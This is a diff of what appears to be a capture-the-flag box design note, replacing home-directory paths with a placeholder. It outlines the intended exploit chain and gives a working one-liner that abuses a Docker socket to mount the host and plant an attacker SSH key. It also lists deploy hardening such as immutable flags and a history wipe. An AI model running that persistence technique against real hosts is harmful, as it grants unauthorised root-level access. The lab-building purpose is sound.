@@ -115,7 +115,7 @@ Why GDB: teaches capability enumeration, uses a recognizable tool with a non-obv
 
 After docker socket escape (container root):
 
-1. Use docker volume mount to write attacker pubkey into `/host/home/ubuntu/.ssh/authorized_keys`
+1. Use docker volume mount to write attacker pubkey into `/host<WORKDIR>/.ssh/authorized_keys`
 2. SSH in as ubuntu (password auth disabled — injection is the only path)
 3. Download and compile kernel LPE (gcc pre-installed, no binary provided)
 4. Get root shell, read `root.txt` (chmod 600)
@@ -125,7 +125,7 @@ Base64 injection technique (avoids space-in-pubkey issues through shell pipeline
 ```bash
 B64=$(base64 -w0 ~/.ssh/id_ed25519.pub)
 docker -H unix:///var/run/docker.sock run --rm -v /:/host alpine sh -c \
-  "mkdir -p /host/home/ubuntu/.ssh && echo ${B64} | base64 -d >> /host/home/ubuntu/.ssh/authorized_keys && chmod 700 /host/home/ubuntu/.ssh && chmod 600 /host/home/ubuntu/.ssh/authorized_keys && chown -R 1000:1000 /host/home/ubuntu/.ssh"
+  "mkdir -p /host<WORKDIR>/.ssh && echo ${B64} | base64 -d >> /host<WORKDIR>/.ssh/authorized_keys && chmod 700 /host<WORKDIR>/.ssh && chmod 600 /host<WORKDIR>/.ssh/authorized_keys && chown -R 1000:1000 /host<WORKDIR>/.ssh"
 ```
 
 ---
@@ -136,10 +136,10 @@ docker -H unix:///var/run/docker.sock run --rm -v /:/host alpine sh -c \
 # configure_ssh() — run during deploy
 sed -i 's/^#*\s*PasswordAuthentication.*/PasswordAuthentication no/' /etc/ssh/sshd_config
 sed -i 's/^#*\s*PubkeyAuthentication.*/PubkeyAuthentication yes/' /etc/ssh/sshd_config
-install -d -m 700 -o ubuntu -g ubuntu /home/ubuntu/.ssh
-: > /home/ubuntu/.ssh/authorized_keys
-chmod 600 /home/ubuntu/.ssh/authorized_keys
-chown ubuntu:ubuntu /home/ubuntu/.ssh/authorized_keys
+install -d -m 700 -o ubuntu -g ubuntu <WORKDIR>/.ssh
+: > <WORKDIR>/.ssh/authorized_keys
+chmod 600 <WORKDIR>/.ssh/authorized_keys
+chown ubuntu:ubuntu <WORKDIR>/.ssh/authorized_keys
 ufw allow 22/tcp >/dev/null 2>&1 || true
 systemctl restart ssh
 ```
@@ -153,8 +153,8 @@ Forcing pubkey-only means SSH key injection via docker socket is the **required*
 ### Immutable flag files
 
 ```bash
-chattr +i /home/ctf/bof.txt /root/docker.txt     # inside container (needs LINUX_IMMUTABLE cap)
-chattr +i /home/ubuntu/user.txt /root/root.txt    # host
+chattr +i <WORKDIR>/bof.txt /root/docker.txt     # inside container (needs LINUX_IMMUTABLE cap)
+chattr +i <WORKDIR>/user.txt /root/root.txt    # host
 ```
 
 Players cannot delete flags to deny others. On redeploy, `chattr -i` before overwriting.
@@ -174,7 +174,7 @@ restore_flag() {
   chown "${owner}:${owner}" "${path}"; chmod "${perms}" "${path}"
   chattr +i "${path}"
 }
-restore_flag /home/ubuntu/user.txt 'FLAG{...}' ubuntu 644
+restore_flag <WORKDIR>/user.txt 'FLAG{...}' ubuntu 644
 restore_flag /root/root.txt        'FLAG{...}' root   600
 EOF
 chmod 700 /root/.flag-watchdog
@@ -188,8 +188,8 @@ crontab /tmp/.ctab && rm -f /tmp/.ctab
 ### Null `.bash_history`
 
 ```bash
-ln -sf /dev/null /home/ctf/.bash_history
-ln -sf /dev/null /home/ubuntu/.bash_history
+ln -sf /dev/null <WORKDIR>/.bash_history
+ln -sf /dev/null <WORKDIR>/.bash_history
 ln -sf /dev/null /root/.bash_history
 ```
 
